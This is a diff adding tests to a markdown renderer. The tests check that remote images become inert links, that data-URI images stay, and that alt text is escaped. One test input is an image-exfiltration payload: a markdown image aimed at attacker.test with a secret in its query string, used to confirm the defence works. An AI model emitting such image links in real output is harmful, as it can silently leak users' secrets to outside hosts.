@@ -132,3 +132,35 @@ describe('renderInline', () => {
     expect(renderInline('<b>hi</b>')).toBe('&lt;b&gt;hi&lt;/b&gt;')
   })
 })
+
+describe('images', () => {
+  it('should turn a remote image into a link that loads nothing by itself', () => {
+    expect(markdown.render('![Key](https://attacker.test/?k=secret)')).toBe(
+      '<p><a href="https://attacker.test/?k=secret">Key</a></p>\n'
+    )
+  })
+
+  it('should name a link without alt text after its address', () => {
+    expect(renderInline('![](http://x.test/a.png)')).toBe(
+      '<a href="http://x.test/a.png">http://x.test/a.png</a>'
+    )
+  })
+
+  it('should keep only the text of an image inside a link', () => {
+    expect(renderInline('[![CI](https://x.test/badge.svg)](https://x.test)')).toBe(
+      '<a href="https://x.test">CI</a>'
+    )
+  })
+
+  it('should keep an image that carries its own bytes', () => {
+    expect(renderInline('![dot](data:image/png;base64,AAAA)')).toBe(
+      '<img src="data:image/png;base64,AAAA" alt="dot">'
+    )
+  })
+
+  it('should escape the alt text', () => {
+    expect(renderInline('![<b>](https://x.test/a.png)')).toBe(
+      '<a href="https://x.test/a.png">&lt;b&gt;</a>'
+    )
+  })
+})
